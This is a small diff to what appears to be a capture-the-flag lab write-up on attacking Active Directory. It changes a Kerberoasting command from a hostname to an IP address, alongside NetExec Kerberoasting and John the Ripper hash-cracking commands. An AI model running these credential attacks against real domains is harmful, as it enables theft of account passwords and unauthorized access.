@@ -95,7 +95,7 @@ nxc ldap ad.thm.local -u 'guest' -p '' --kerberoasting kerberoastables.txt
 ```
 or
 ```bash
-GetUserSPNs.py thm.local/guest -no-pass -dc-ip ad.thm.local -request -outputfile kerberoast.hashes
+GetUserSPNs.py thm.local/guest -no-pass -dc-ip 10.49.130.208 -request -outputfile kerberoast.hashes
 ```
 ```bash
 john kerberoastables.txt --wordlist=/usr/share/wordlists/rockyou.txt
